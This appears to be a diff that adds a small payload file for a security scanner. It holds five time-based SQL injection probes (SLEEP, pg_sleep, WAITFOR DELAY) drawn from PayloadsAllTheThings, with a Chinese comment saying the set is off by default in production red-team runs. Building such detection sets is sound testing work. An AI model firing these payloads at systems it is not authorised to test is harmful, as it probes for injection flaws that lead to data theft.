@@ -1,0 +1,8 @@
+# family: sqli.time
+# source: PayloadsAllTheThings/SQL Injection/README.md#Time Based Injection
+# signal: timing | risk: P | 3/3 延迟才确认；生产 redteam 默认关闭
+1 AND SLEEP(3)
+1 AND SLEEP(3) --
+1 AND pg_sleep(3)
+1; WAITFOR DELAY '0:0:3'
+1 AND (SELECT 1 FROM (SELECT SLEEP(3))a)
